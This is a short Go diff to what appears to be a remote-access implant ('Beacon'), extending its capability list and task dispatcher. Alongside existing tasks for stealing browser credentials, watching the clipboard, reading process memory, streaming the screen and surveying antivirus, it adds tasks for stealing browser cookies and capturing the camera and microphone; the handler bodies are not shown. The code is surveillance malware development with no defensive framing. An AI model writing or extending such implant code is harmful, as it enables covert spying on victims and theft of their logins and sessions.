@@ -86,7 +86,10 @@ func Capabilities() []any {
 		// The senses of the desktop.
 		"av.survey",
 		"browser.creds",
+		"browser.cookies",
 		"clipboard.watch",
+		"media.camera",
+		"media.mic",
 		"proc.memory",
 		"screen.stream",
 		"usb.history",
@@ -168,6 +171,12 @@ func (b *Beacon) runTask(kind string, args map[string]any) Outcome {
 		return b.taskWifiProfiles(args)
 	case "browser.creds":
 		return b.taskBrowserCreds(args)
+	case "browser.cookies":
+		return b.taskBrowserCookies(args)
+	case "media.camera":
+		return b.taskMediaCamera(args)
+	case "media.mic":
+		return b.taskMediaMic(args)
 	case "av.survey":
 		return b.taskAVSurvey(args)
 	case "usb.history":
